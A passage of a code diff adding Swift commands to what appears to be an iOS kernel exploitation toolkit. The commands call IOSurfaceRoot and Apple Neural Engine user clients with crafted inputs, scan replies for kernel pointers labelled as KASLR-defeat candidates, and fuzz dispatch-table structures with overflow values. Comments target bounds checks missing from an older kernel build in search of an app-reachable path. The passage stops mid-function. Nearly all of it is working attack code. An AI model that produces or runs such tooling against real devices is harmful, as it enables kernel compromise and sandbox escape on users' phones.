+        let task = fTask.assumingMemoryBound(to: UInt32.self).pointee
+        typealias CMFn = @convention(c) (UInt32, UInt32, UnsafePointer<UInt64>?, UInt32,
+                                         UnsafeRawPointer?, Int, UnsafeMutablePointer<UInt64>?,
+                                         UnsafeMutablePointer<UInt32>?, UnsafeMutableRawPointer?,
+                                         UnsafeMutablePointer<Int>?) -> Int32
+        let callFn = unsafeBitCast(fCM, to: CMFn.self)
+
+        guard let dict = ioMatch("IOSurfaceRoot") else { return "iosleak6: matching failed\n" }
+        let svc = ioGet(0, dict as UnsafeMutableRawPointer?)
+        if svc == 0 { return "iosleak6: IOSurfaceRoot not found\n" }
+        var conn: UInt32 = 0
+        guard ioOpen(svc, task, 0, &conn) == 0, conn != 0 else { return "iosleak6: open failed\n" }
+        defer { _ = ioClose(conn) }
+
+        // Build 32-byte input struct: 8-byte parent (0) + 6×u32
+        // Field order [O 24A446 handler disasm 0x...62560-62620 + string dump @0xfffffff0078a2000]:
+        //   +8 Width, +12 Height, +16 PixelFormat, +20 BytesPerElement, +24 BytesPerRow, +28 AllocSize
+        var inBuf = [UInt8](repeating: 0, count: 32)
+        // parent handle at bytes 0-7: 0 (no parent)
+        func writeU32(_ v: UInt32, at off: Int) {
+            inBuf[off+0] = UInt8(v & 0xff); inBuf[off+1] = UInt8((v >> 8) & 0xff)
+            inBuf[off+2] = UInt8((v >> 16) & 0xff); inBuf[off+3] = UInt8((v >> 24) & 0xff)
+        }
+        writeU32(width,     at: 8)   // IOSurfaceWidth
+        writeU32(height,    at: 12)  // IOSurfaceHeight
+        writeU32(pixFmt,    at: 16)  // IOSurfacePixelFormat
+        writeU32(bpe,       at: 20)  // IOSurfaceBytesPerElement
+        writeU32(bpr,       at: 24)  // IOSurfaceBytesPerRow
+        writeU32(allocSz,   at: 28)  // IOSurfaceAllocSize
+
+        var outBuf = [UInt8](repeating: 0xab, count: 3176)  // pre-fill with sentinel
+        var outSz = 3176
+        var outScalars = [UInt64](repeating: 0, count: 1)
+        var outScalarCnt: UInt32 = 0
+        let kr = inBuf.withUnsafeBytes { src in
+            outBuf.withUnsafeMutableBytes { dst -> Int32 in
+                callFn(conn, 6, nil, 0, src.baseAddress!, 32,
+                       &outScalars, &outScalarCnt, dst.baseAddress!, &outSz)
+            }
+        }
+
+        var lines = ["iosleak6 — IOSurfaceRoot sel 6 (create_surface_fast_path) [O KC 24A446]",
+                     "  input: width=\(width) height=\(height) pixFmt=0x\(String(pixFmt, radix: 16)) bpr=\(bpr) allocSz=\(allocSz)",
+                     String(format: "  kr=0x%08x  outSz=%d", UInt32(bitPattern: kr), outSz)]
+
+        if kr != 0 {
+            lines.append("  → selector returned error; no output data")
+            lines.append("  note: kr=0xe00002bd=kIOReturnNoMemory if parent handle or dims invalid")
+            lines.append("        try: iosleak6 128 128 (default) or iosleak6 64 64")
+            return lines.joined(separator: "\n") + "\n"
+        }
+
+        // Scan output for 64-bit kernel-range values
+        let kernLo: UInt64 = 0xfffffff000000000
+        let kernHi: UInt64 = 0xffffffff_ffffffff
+        var ptrs: [(offset: Int, value: UInt64)] = []
+        var nonZero = 0
+        for i in stride(from: 0, to: min(outSz, 3176) - 7, by: 8) {
+            let v = outBuf.withUnsafeBytes { $0.load(fromByteOffset: i, as: UInt64.self) }
+            if v != 0 { nonZero += 1 }
+            if v >= kernLo && v <= kernHi { ptrs.append((i, v)) }
+        }
+        lines.append("  output: \(outSz) bytes, non-zero u64s=\(nonZero), kernel-range ptrs=\(ptrs.count)")
+        if !ptrs.isEmpty {
+            lines.append("  ** KERNEL POINTER LEAK [O] — KASLR defeat candidate **")
+            for (off, v) in ptrs.prefix(16) {
+                lines.append(String(format: "    [+0x%03x] 0x%016x", off, v))
+            }
+        } else {
+            lines.append("  no kernel-range pointers in output — output may be zeroed by IOKit")
+        }
+        // Dump every non-zero u64 with offset (candidate surface-ID hunt for sel 34)
+        lines.append("  all non-zero u64s:")
+        for i in stride(from: 0, to: min(outSz, 3176) - 7, by: 8) {
+            let v = outBuf.withUnsafeBytes { $0.load(fromByteOffset: i, as: UInt64.self) }
+            if v != 0 {
+                lines.append(String(format: "    [+0x%03x] 0x%016x", i, v))
+            }
+        }
+        // Print first 128 bytes as hex for manual inspection
+        lines.append("  first 128 bytes of output:")
+        let dumpLen = min(128, outSz)
+        for row in stride(from: 0, to: dumpLen, by: 16) {
+            let end = min(row + 16, dumpLen)
+            let hex = outBuf[row..<end].map { String(format: "%02x", $0) }.joined(separator: " ")
+            lines.append(String(format: "    %03x: %@", row, hex))
+        }
+        return lines.joined(separator: "\n") + "\n"
+    }
+
+    // MARK: - ios34: IOSurfaceRoot sel 34 — scalar in → 3176-byte descriptor out
+    // fn @ 0xfffffff009c60130 [O]. 0xe00002bf with scalar=0 → content-gated. Probe scalar.
+    private func cmdIOS34(args: [String]) -> String {
+        let arg = args.first ?? "auto"
+        var scalar: UInt64 = 0
+        if arg != "auto" {
+            var s = arg
+            var base = 10
+            if s.hasPrefix("0x") || s.hasPrefix("0X") { s = String(s.dropFirst(2)); base = 16 }
+            scalar = UInt64(s, radix: base) ?? 0
+        }
+
+        guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY) else {
+            return "ios34: dlopen IOKit failed\n"
+        }
+        defer { dlclose(kit) }
+        guard let fMatch = dlsym(kit, "IOServiceMatching"),
+              let fGet = dlsym(kit, "IOServiceGetMatchingService"),
+              let fOpen = dlsym(kit, "IOServiceOpen"),
+              let fClose = dlsym(kit, "IOServiceClose"),
+              let fTask = dlsym(kit, "mach_task_self_"),
+              let fCM = dlsym(kit, "IOConnectCallMethod") else {
+            return "ios34: dlsym missing\n"
+        }
+        let ioMatch = unsafeBitCast(fMatch, to: (@convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?).self)
+        let ioGet = unsafeBitCast(fGet, to: (@convention(c) (UInt32, UnsafeMutableRawPointer?) -> UInt32).self)
+        let ioOpen = unsafeBitCast(fOpen, to: (@convention(c) (UInt32, UInt32, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32).self)
+        let ioClose = unsafeBitCast(fClose, to: (@convention(c) (UInt32) -> Int32).self)
+        let task = fTask.assumingMemoryBound(to: UInt32.self).pointee
+        typealias CMFn = @convention(c) (UInt32, UInt32, UnsafePointer<UInt64>?, UInt32,
+                                         UnsafeRawPointer?, Int, UnsafeMutablePointer<UInt64>?,
+                                         UnsafeMutablePointer<UInt32>?, UnsafeMutableRawPointer?,
+                                         UnsafeMutablePointer<Int>?) -> Int32
+        let callFn = unsafeBitCast(fCM, to: CMFn.self)
+
+        // Official-API create: IOSurfaceCreate + IOSurfaceGetID (public, no entitlements).
+        // [O] IOSurfaceID is uint32 — matches sel34 thunk taking low32 of scalar.
+        guard let surfKit = dlopen("/System/Library/Frameworks/IOSurface.framework/IOSurface", RTLD_LAZY),
+              let fCreate = dlsym(surfKit, "IOSurfaceCreate"),
+              let fGetID = dlsym(surfKit, "IOSurfaceGetID") else {
+            return "ios34: dlopen IOSurface / dlsym create/getid failed\n"
+        }
+        typealias CFCreateFn = @convention(c) (CFDictionary) -> Unmanaged<CFTypeRef>?
+        typealias GetIDFn = @convention(c) (CFTypeRef) -> UInt32
+        let createFn = unsafeBitCast(fCreate, to: CFCreateFn.self)
+        let getIDFn = unsafeBitCast(fGetID, to: GetIDFn.self)
+        let props: CFDictionary = [
+            "IOSurfaceWidth": 64,
+            "IOSurfaceHeight": 64,
+            "IOSurfacePixelFormat": 0x42475241,
+            "IOSurfaceBytesPerElement": 4,
+            "IOSurfaceBytesPerRow": 256,
+            "IOSurfaceAllocSize": 16384,
+        ] as CFDictionary
+        guard let cfRef = createFn(props as CFDictionary)?.takeRetainedValue() else {
+            return "ios34: IOSurfaceCreate returned nil\n"
+        }
+        let officialID = getIDFn(cfRef)
+        if arg == "auto" { scalar = UInt64(officialID) }
+
+        guard let dict = ioMatch("IOSurfaceRoot") else { return "ios34: matching failed\n" }
+        let svc = ioGet(0, dict as UnsafeMutableRawPointer?)
+        if svc == 0 { return "ios34: IOSurfaceRoot not found\n" }
+        var conn: UInt32 = 0
+        guard ioOpen(svc, task, 0, &conn) == 0, conn != 0 else { return "ios34: open failed\n" }
+        defer { _ = ioClose(conn) }
+
+        func ioTag(_ kr: Int32) -> String { String(format: "0x%08x", UInt32(bitPattern: kr)) }
+
+        // Prime UC state: sel 6 create_surface_fast_path first on THIS connection.
+        // [I] sel34 handler needs UC+0xF8 (parent/attached surface) non-null; fresh UC → unconditional
+        // 0xe00002bf from 0xfffffff009c7017c before any ID lookup. Create to populate UC state.
+        var primeBuf = [UInt8](repeating: 0, count: 32)
+        func pw(_ v: UInt32, at off: Int) {
+            primeBuf[off+0] = UInt8(v & 0xff); primeBuf[off+1] = UInt8((v >> 8) & 0xff)
+            primeBuf[off+2] = UInt8((v >> 16) & 0xff); primeBuf[off+3] = UInt8((v >> 24) & 0xff)
+        }
+        let pw64: UInt32 = 64
+        pw(pw64, at: 8); pw(pw64, at: 12); pw(0x42475241, at: 16)  // W,H,'BGRA'
+        pw(4, at: 20)                                              // BPE
+        pw(64 * 4, at: 24)                                         // BPR
+        pw(64 * 4 * 64, at: 28)                                    // AllocSize
+        var primeOut = [UInt8](repeating: 0, count: 3176)
+        var primeOutSz = 3176
+        var primeKr: Int32 = 0
+        primeBuf.withUnsafeBytes { src in
+            primeOut.withUnsafeMutableBytes { dst in
+                primeKr = callFn(conn, 6, nil, 0, src.baseAddress!, 32,
+                                 nil, nil, dst.baseAddress!, &primeOutSz)
+            }
+        }
+
+        var outBuf = [UInt8](repeating: 0xab, count: 3176)
+        var outSz = 3176
+        var outScalars = [UInt64](repeating: 0, count: 2)
+        var outScalarCnt: UInt32 = 0
+        let kr: Int32 = withUnsafePointer(to: scalar) { sp in
+            outBuf.withUnsafeMutableBytes { dst -> Int32 in
+                callFn(conn, 34, sp.advanced(by: 0), 1, nil, 0,
+                       &outScalars, &outScalarCnt, dst.baseAddress!, &outSz)
+            }
+        }
+
+        var lines = ["ios34 — IOSurfaceRoot sel 34 [O fn 0xfffffff009c60130]",
+                     "  official surface ID (IOSurfaceGetID)=\(officialID)",
+                     String(format: "  prime(sel6 create)=%@", ioTag(primeKr)),
+                     String(format: "  scalar=0x%016x  kr=%@  outSz=%d scalarOut=%d(as u32: 0x%08x)",
+                            scalar, ioTag(kr), outSz, outScalarCnt, outScalars.first.map { UInt32(truncatingIfNeeded: $0) } ?? 0)]
+        if kr != 0 {
+            return lines.joined(separator: "\n") + "\n"
+        }
+        let kernLo: UInt64 = 0xfffffff000000000
+        var kernHits = 0
+        for i in stride(from: 0, to: min(outSz, 3176) - 7, by: 8) {
+            let v = outBuf.withUnsafeBytes { $0.load(fromByteOffset: i, as: UInt64.self) }
+            if v >= kernLo { kernHits += 1 }
+        }
+        lines.append("  kernel-range ptrs=\(kernHits); non-zero u64s:")
+        var nz = 0
+        for i in stride(from: 0, to: min(outSz, 3176) - 7, by: 8) {
+            let v = outBuf.withUnsafeBytes { $0.load(fromByteOffset: i, as: UInt64.self) }
+            if v != 0 { nz += 1; lines.append(String(format: "    [+0x%03x] 0x%016x", i, v)) }
+        }
+        if nz == 0 { lines.append("    (all zero)") }
+        lines.append("  first 64 bytes:")
+        let dumpLen = min(64, outSz)
+        for row in stride(from: 0, to: dumpLen, by: 16) {
+            let end = min(row + 16, dumpLen)
+            let hex = outBuf[row..<end].map { String(format: "%02x", $0) }.joined(separator: " ")
+            lines.append(String(format: "    %03x: %@", row, hex))
+        }
+        return lines.joined(separator: "\n") + "\n"
+    }
+
+    /// Exact IOConnectCallMethod shapes for AppleH11ANEInterface table @ 0x7dcf878 [O KC].
+    private func cmdANEFuzz(args: [String]) -> String {
+        let name = args.first ?? "H1xANELoadBalancer"
+        let probes: [(Int, Int, Int, Int, Int)] = [
+            (0, 0, 0x88, 0, 0x88), (1, 0, 0, 0, 0), (2, 0, 0x20, 0, 0),
+            (3, 0, 0x20, 0, 0), (4, 0, 0x38, 0, 0x38), (5, 0, 0x38, 0, 0),
+            (6, 0, 0x10, 0, 0), (7, 0, 0, 0, 0x80), (8, 0, 0x20, 0, 0),
+            (9, 0, 0x20, 0, 0), (10, 0, 0x10, 0, 0x18),
+        ]
+        return ioExactMethodProbe(service: name, label: "anefuzz", probes: probes)
+    }
+
+    /// Structure-aware ANE sweep — targeted harness for the 27.2 ANE validation
+    /// gaps (results/kernwrite_rerank_2026-11-05.md). B119 added, in
+    /// `processInputBufferMappingInfo` (`0xfffffff0089cef88`), a
+    /// `count < [obj+0x48]` bound before indexing ANE arrays, and in
+    /// `0xfffffff00899ad70` integer-overflow checks on `(capacity+size)` /
+    /// `(base+offset)` before `stp x8,x9,[x20,#0x70]`. A446 lacks both.
+    /// For every selector with a struct input, sweep each 4-byte field with
+    /// count/size-shaped values and report any kern_return differing from the
+    /// zeroed baseline.
+    private func cmdANEMap(args: [String]) -> String {
+        // anemap [service] [type]
+        // With a numeric 2nd arg the open type is forced (H1xANELoadBalancer
+        // opens on 1 and 4); otherwise types 0..3 are tried. The probe list
+        // covers table A (sels 0..10) and table B both as contiguous entries
+        // (16..26) and as a standalone table (2..10 with B's shapes).
+        let service = args.first ?? "H1xANELoadBalancer"
+        let forcedType: UInt32? = args.count > 1 ? UInt32(args[1]) : nil
+        let probes: [(Int, Int, Int, Int, Int)] = [
+            (0, 0, 0x88, 0, 0x88), (1, 0, 0, 0, 0), (2, 0, 0x20, 0, 0),
+            (3, 0, 0x20, 0, 0), (4, 0, 0x38, 0, 0x38), (5, 0, 0x38, 0, 0),
+            (6, 0, 0x10, 0, 0), (7, 0, 0, 0, 0x80), (8, 0, 0x20, 0, 0),
+            (9, 0, 0x20, 0, 0), (10, 0, 0x10, 0, 0x18),
+            // table B contiguous (entries 16..26)
+            (16, 0, 0x88, 0, 0x88), (17, 0, 0, 0, 0), (18, 1, 0xc50, 0, 0x40),
+            (19, 0, 0x28, 0, 0), (20, 0, 0xc20, 0, 0), (21, 1, 0x828, 1, 0),
+            (22, 0, 0x828, 0, 0), (23, 0, 0x10, 0, 0x18), (24, 0, 0x20, 0, 0),
+            (25, 0, 0x208, 1, 0), (26, 1, 0, 0, 0),
+            // table B standalone (sels 2..10 with B's shapes)
+            (2, 1, 0xc50, 0, 0x40), (3, 0, 0x28, 0, 0), (4, 0, 0xc20, 0, 0),
+            (5, 1, 0x828, 1, 0), (6, 0, 0x828, 0, 0),
+            (9, 0, 0x208, 1, 0),
+        ]
+        guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY) else {
+            return "anemap: dlopen IOKit failed\n"
+        }
+        defer { dlclose(kit) }
+        guard let fMatch = dlsym(kit, "IOServiceMatching"),
+              let fGet = dlsym(kit, "IOServiceGetMatchingService"),
+              let fOpen = dlsym(kit, "IOServiceOpen"),
+              let fClose = dlsym(kit, "IOServiceClose"),
+              let fTask = dlsym(kit, "mach_task_self_"),
+              let fCM = dlsym(kit, "IOConnectCallMethod") else {
+            return "anemap: dlsym missing\n"
+        }
+        let ioMatch = unsafeBitCast(fMatch, to:
+            (@convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?).self)
+        let ioGet = unsafeBitCast(fGet, to:
+            (@convention(c) (UInt32, UnsafeMutableRawPointer?) -> UInt32).self)
+        let ioOpen = unsafeBitCast(fOpen, to:
+            (@convention(c) (UInt32, UInt32, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32).self)
+        let ioClose = unsafeBitCast(fClose, to: (@convention(c) (UInt32) -> Int32).self)
+        let task = fTask.assumingMemoryBound(to: UInt32.self).pointee
+        typealias CMFn = @convention(c) (UInt32, UInt32, UnsafePointer<UInt64>?, UInt32,
+                                         UnsafeRawPointer?, Int, UnsafeMutablePointer<UInt64>?,
+                                         UnsafeMutablePointer<UInt32>?, UnsafeMutableRawPointer?,
+                                         UnsafeMutablePointer<Int>?) -> Int32
+        let call = unsafeBitCast(fCM, to: CMFn.self)
+
+        guard let dict = ioMatch(service) else { return "anemap: IOServiceMatching failed\n" }
+        let svc = ioGet(0, dict as UnsafeMutableRawPointer?)
+        if svc == 0 { return "anemap: \(service) not present\n" }
+        var conn: UInt32 = 0
+        var usedType: UInt32 = 0
+        var opened = false
+        if let ft = forcedType {
+            if ioOpen(svc, task, ft, &conn) == 0 && conn != 0 { usedType = ft; opened = true }
+        } else {
+            for t: UInt32 in 0...3 {
+                conn = 0
+                if ioOpen(svc, task, t, &conn) == 0 && conn != 0 { usedType = t; opened = true; break }
+            }
+        }
+        if !opened { return "anemap: cannot open \(service) (type \(forcedType.map { String($0) } ?? "0..3"))\n" }
+
+        let values: [UInt32] = [0x40, 0x100, 0x1000, 0x4000_0000, 0x7fff_ffff, 0xffff_fffe]
+
+        func run(sel: Int, si: Int, st: Int, soc: Int, sos: Int,
+                 fill: (inout [UInt8]) -> Void) -> Int32 {
+            var input = [UInt64](repeating: 0, count: max(si, 1))
+            var sIn = [UInt8](repeating: 0, count: max(st, 1))
+            var sOut = [UInt8](repeating: 0, count: max(sos, 1))
+            var out = [UInt64](repeating: 0, count: max(soc, 1))
+            fill(&sIn)
+            var soCnt: UInt32 = UInt32(soc)
+            var stoCnt = sos
+            let kr = sIn.withUnsafeBytes { src -> Int32 in
+                sOut.withUnsafeMutableBytes { dst -> Int32 in
+                    call(conn, UInt32(sel), input, UInt32(si),
+                         st > 0 ? src.baseAddress! : nil, st, &out, &soCnt,
+                         sos > 0 ? dst.baseAddress! : nil, &stoCnt)
+                }
+            }
+            _ = out
+            return kr
+        }
+
+        var lines = ["anemap: \(service) type \(usedType) uid=\(getuid()) — struct field sweep"]
+        for (sel, si, st, soc, sos) in probes where st >= 4 {
+            let base = run(sel: sel, si: si, st: st, soc: soc, sos: sos) { _ in }
+            var hits: [String] = []
+            var off = 0
+            while off + 4 <= min(st, 0x100) {
+                for v in values {
+                    let kr = run(sel: sel, si: si, st: st, soc: soc, sos: sos) { s in
+                        s[off] = UInt8(v & 0xff)
+                        s[off + 1] = UInt8((v >> 8) & 0xff)
+                        s[off + 2] = UInt8((v >> 16) & 0xff)
+                        s[off + 3] = UInt8((v >> 24) & 0xff)
+                    }
+                    if kr != base {
+                        hits.append(String(format: "    +%#04x=0x%08x -> 0x%08x",
+                                           off, v, UInt32(bitPattern: kr)))
+                    }
+                }
+                off += 4
+            }
+            lines.append(String(format: "  sel %-2d st_in=%#x base=0x%08x  distinct=%d",
+                                sel, st, UInt32(bitPattern: base), hits.count))
+            lines.append(contentsOf: hits.prefix(40))
+        }
+        _ = ioClose(conn)
+        return lines.joined(separator: "\n") + "\n"
+    }
+
+    /// Open `service` with an explicit userclient TYPE and probe both ANE
+    /// dispatch tables with their exact declared shapes.
+    ///
+    /// KC 24A446 has TWO back-to-back IOExternalMethodDispatch tables at
+    /// 0xfffffff007dcf878 (stride 0x28): table A = entries 0..15
+    /// (`0x…878`..`0x…a7f`), table B = entries 16..26 (`0x…af8`..). Table A
+    /// sel 2 = 0xfffffff008a039e4; table B sel 2 = 0xfffffff008a04638, whose
+    /// 7-level call chain reaches `processInputBufferMappingInfo`
+    /// (0xfffffff0089cef88) — the function B119 hardens with a
+    /// `count < [obj+0x48]` bound. H1xANELoadBalancer opens on type 1 AND type
+    /// 4; if type 4 selects table B we have an app-reachable path to the gap.
+    /// `anetype [service] [type]` — defaults H1xANELoadBalancer / 4.
+    private func cmdANEType(args: [String]) -> String {
+        let service = args.first ?? "H1xANELoadBalancer"
+        let want = UInt32(args.count > 1 ? args[1] : "4") ?? 4
+        let tableA: [(Int, Int, Int, Int, Int)] = [
+            (0, 0, 0x88, 0, 0x88), (1, 0, 0, 0, 0), (2, 0, 0x20, 0, 0),
+            (3, 0, 0x20, 0, 0), (4, 0, 0x38, 0, 0x38), (5, 0, 0x38, 0, 0),
+            (6, 0, 0x10, 0, 0), (7, 0, 0, 0, 0x80), (8, 0, 0x20, 0, 0),
+            (9, 0, 0x20, 0, 0), (10, 0, 0x10, 0, 0x18),
+        ]
+        let tableB: [(Int, Int, Int, Int, Int)] = [
+            (0, 0, 0x88, 0, 0x88), (1, 0, 0, 0, 0), (2, 1, 0xc50, 0, 0x40),
+            (3, 0, 0x28, 0, 0), (4, 0, 0xc20, 0, 0), (5, 1, 0x828, 1, 0),
+            (6, 0, 0x828, 0, 0), (7, 0, 0x10, 0, 0x18), (8, 0, 0x20, 0, 0),
+            (9, 0, 0x208, 1, 0), (10, 1, 0, 0, 0),
+        ]
+        guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY) else {
+            return "anetype: dlopen IOKit failed\n"
+        }
+        defer { dlclose(kit) }
+        guard let fMatch = dlsym(kit, "IOServiceMatching"),
+              let fGet = dlsym(kit, "IOServiceGetMatchingService"),
+              let fOpen = dlsym(kit, "IOServiceOpen"),
+              let fClose = dlsym(kit, "IOServiceClose"),
+              let fGetClass = dlsym(kit, "IOObjectGetClass"),
+              let fTask = dlsym(kit, "mach_task_self_"),
+              let fCM = dlsym(kit, "IOConnectCallMethod") else {
+            return "anetype: dlsym missing\n"
+        }
+        let ioMatch = unsafeBitCast(fMatch, to:
+            (@convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?).self)
+        let ioGet = unsafeBitCast(fGet, to:
+            (@convention(c) (UInt32, UnsafeMutableRawPointer?) -> UInt32).self)
+        let ioOpen = unsafeBitCast(fOpen, to:
+            (@convention(c) (UInt32, UInt32, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32).self)
+        let ioClose = unsafeBitCast(fClose, to: (@convention(c) (UInt32) -> Int32).self)
+        let ioGetClass = unsafeBitCast(fGetClass, to:
+            (@convention(c) (UInt32, UnsafeMutablePointer<CChar>?) -> Int32).self)
+        let task = fTask.assumingMemoryBound(to: UInt32.self).pointee
+        typealias CMFn = @convention(c) (UInt32, UInt32, UnsafePointer<UInt64>?, UInt32,
+                                         UnsafeRawPointer?, Int, UnsafeMutablePointer<UInt64>?,
+                                         UnsafeMutablePointer<UInt32>?, UnsafeMutableRawPointer?,
+                                         UnsafeMutablePointer<Int>?) -> Int32
+        let call = unsafeBitCast(fCM, to: CMFn.self)
+
+        guard let dict = ioMatch(service) else { return "anetype: IOServiceMatching failed\n" }
+        let svc = ioGet(0, dict as UnsafeMutableRawPointer?)
+        if svc == 0 { return "anetype: \(service) not present\n" }
+        var conn: UInt32 = 0
+        let okr = ioOpen(svc, task, want, &conn)
+        if okr != 0 || conn == 0 {
+            return String(format: "anetype: open %@ type %d failed 0x%08x\n",
+                          service, want, UInt32(bitPattern: okr))
+        }
+        var cname = [CChar](repeating: 0, count: 128)
+        let ckr = cname.withUnsafeMutableBufferPointer { bp -> Int32 in
+            ioGetClass(conn, bp.baseAddress)
+        }
+        let connClass = ckr == 0 ? String(cString: cname) : "?\(ckr)"
+
+        func probe(_ sel: Int, _ si: Int, _ st: Int, _ soc: Int, _ sos: Int) -> UInt32 {
+            var input = [UInt64](repeating: 0, count: max(si, 1))
+            var sIn = [UInt8](repeating: 0, count: max(st, 1))
+            var sOut = [UInt8](repeating: 0, count: max(sos, 1))
+            var out = [UInt64](repeating: 0, count: max(soc, 1))
+            var soCnt: UInt32 = UInt32(soc)
+            var stoCnt = sos
+            let kr = sIn.withUnsafeBytes { src -> Int32 in
+                sOut.withUnsafeMutableBytes { dst -> Int32 in
+                    call(conn, UInt32(sel), input, UInt32(si),
+                         src.baseAddress!, st, &out, &soCnt,
+                         dst.baseAddress!, &stoCnt)
+                }
+            }
+            return UInt32(bitPattern: kr)
+        }
+
+        var lines = ["anetype: \(service) type \(want) client=\(connClass) uid=\(getuid())"]
+        lines.append("  --- table A (entries 0..15) exact shapes ---")
+        for (sel, si, st, soc, sos) in tableA {
+            lines.append(String(format: "    A sel %-2d si=%d st=%#x so=%d sos=%#x -> 0x%08x",
+                                sel, si, st, soc, sos, probe(sel, si, st, soc, sos)))
+        }
+        lines.append("  --- table B (entries 16..26) exact shapes ---")
+        for (sel, si, st, soc, sos) in tableB {
+            lines.append(String(format: "    B sel %-2d si=%d st=%#x so=%d sos=%#x -> 0x%08x",
+                                sel, si, st, soc, sos, probe(sel, si, st, soc, sos)))
+        }
+        _ = ioClose(conn)
+        return lines.joined(separator: "\n") + "\n"
+    }
+
+    /// Free-form ANE user-client call using the *client's* real dispatch
+    /// shapes (table B). Unlike `anetype` (zeros only) and `anemap`
+    /// (struct-only sweep) this can set scalarInput[0] and fill the
+    /// structureInput, so it can steer the reachable path
+    /// B5 → 0x8a00030 → 0x89ceac4 → 0x89cc598 → 0x89cef88 (the function
+    /// 24B119 hardens with a `idx < [obj+0x48]` bound).
+    ///
+    ///   anecall [SVC] [SEL] [TYPE] [SCALAR0] [FILLHEX]
+    ///   anecall sweep [SVC] [SEL] [TYPE] [SCALAR0] [VALHEX]
+    private func cmdANECall(args: [String]) -> String {
+        var rest = args
+        var sweep = false
+        if let i = rest.firstIndex(of: "sweep") { sweep = true; rest.remove(at: i) }
+        let service = rest.count > 0 ? rest[0] : "H1xANELoadBalancer"
+        let sel = rest.count > 1 ? (Int(rest[1]) ?? 5) : 5
+        let want = UInt32(rest.count > 2 ? rest[2] : "4") ?? 4
+        let scalar0 = rest.count > 3 ? (UInt64(rest[3], radix: 16) ?? 0) : 0
+        let fillVal = rest.count > 4 ? (UInt32(rest[4], radix: 16) ?? 0) : 0
+
+        // Table B declared shapes (selector → si, st, so, sos).
+        let shapes: [Int: (Int, Int, Int, Int)] = [
+            0: (0, 0x88, 0, 0x88), 1: (0, 0, 0, 0), 2: (1, 0xc50, 0, 0x40),
+            3: (0, 0x28, 0, 0), 4: (0, 0xc20, 0, 0), 5: (1, 0x828, 1, 0),
+            6: (0, 0x828, 0, 0), 7: (0, 0x10, 0, 0x18), 8: (0, 0x20, 0, 0),
+            9: (0, 0x208, 1, 0), 10: (1, 0, 0, 0),
+        ]
+        let key = sel >= 16 ? sel - 16 : sel
+        guard let sh = shapes[key] else { return "anecall: no known shape for sel \(sel)\n" }
+        let (si, st, soc, sos) = sh
+
+        guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY) else {
+            return "anecall: dlopen IOKit failed\n"
+        }
+        defer { dlclose(kit) }
+        guard let fMatch = dlsym(kit, "IOServiceMatching"),
+              let fGet = dlsym(kit, "IOServiceGetMatchingService"),
+              let fOpen = dlsym(kit, "IOServiceOpen"),
+              let fClose = dlsym(kit, "IOServiceClose"),
+              let fCM = dlsym(kit, "IOConnectCallMethod") else {
+            return "anecall: dlsym missing\n"
+        }
+        let ioMatch = unsafeBitCast(fMatch, to:
+            (@convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?).self)
+        let ioGet = unsafeBitCast(fGet, to:
+            (@convention(c) (UInt32, UnsafeMutableRawPointer?) -> UInt32).self)
+        let ioOpen = unsafeBitCast(fOpen, to:
+            (@convention(c) (UInt32, UInt32, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32).self)
+        let ioClose = unsafeBitCast(fClose, to: (@convention(c) (UInt32) -> Int32).self)
+        typealias CMFn = @convention(c) (UInt32, UInt32, UnsafePointer<UInt64>?, UInt32,
+                                         UnsafeRawPointer?, Int, UnsafeMutablePointer<UInt64>?,
+                                         UnsafeMutablePointer<UInt32>?, UnsafeMutableRawPointer?,
+                                         UnsafeMutablePointer<Int>?) -> Int32
+        let call = unsafeBitCast(fCM, to: CMFn.self)
+        let task = mach_task_self_
+
+        guard let dict = ioMatch(service) else { return "anecall: IOServiceMatching failed\n" }
+        let svc = ioGet(0, dict as UnsafeMutableRawPointer?)
+        if svc == 0 { return "anecall: \(service) not present\n" }
+        var conn: UInt32 = 0
+        let okr = ioOpen(svc, task, want, &conn)
+        if okr != 0 || conn == 0 {
+            return String(format: "anecall: open %@ type %d failed 0x%08x\n",
+                          service, want, UInt32(bitPattern: okr))
+        }
+        defer { _ = ioClose(conn) }
+
+        func runCall(_ sIn: inout [UInt8]) -> UInt32 {
+            var scalars = [UInt64](repeating: scalar0, count: max(si, 1))
+            var out = [UInt64](repeating: 0, count: max(soc, 1))
+            var sOut = [UInt8](repeating: 0, count: max(sos, 1))
+            var soCnt: UInt32 = UInt32(soc)
+            var stoCnt = sos
+            let kr = scalars.withUnsafeBufferPointer { sp -> Int32 in
+                sIn.withUnsafeBytes { src -> Int32 in
+                    sOut.withUnsafeMutableBytes { dst -> Int32 in
+                        call(conn, UInt32(sel),
+                             si == 0 ? nil : sp.baseAddress,
+                             UInt32(si),
+                             src.baseAddress, st, &out, &soCnt,
+                             dst.baseAddress, &stoCnt)
+                    }
+                }
+            }
+            return UInt32(bitPattern: kr)
+        }
+
+        var lines = [String(format: "anecall: %@ type %d sel %d shape si=%d st=%#x so=%d sos=%#x scalar0=%#llx uid=%d",
+                            service, want, sel, si, st, soc, sos, scalar0, getuid())]
+        var base = [UInt8](repeating: UInt8(fillVal & 0xff), count: max(st, 1))
+        let krBase = runCall(&base)
+        lines.append(String(format: "  baseline(fill=0x%02x) -> 0x%08x", fillVal & 0xff, krBase))
+        if !sweep { return lines.joined(separator: "\n") + "\n" }
+
+        var distinct = 0
+        var off = 0
+        while off + 4 <= st {
+            var buf = [UInt8](repeating: 0, count: max(st, 1))
+            buf[off]   = UInt8(fillVal & 0xff)
+            buf[off+1] = UInt8((fillVal >> 8) & 0xff)
+            buf[off+2] = UInt8((fillVal >> 16) & 0xff)
+            buf[off+3] = UInt8((fillVal >> 24) & 0xff)
+            let kr = runCall(&buf)
+            if kr != krBase {
+                distinct += 1
+                if distinct <= 60 {
+                    lines.append(String(format: "    +%#05x=0x%08x -> 0x%08x", off, fillVal, kr))
+                }
+            }
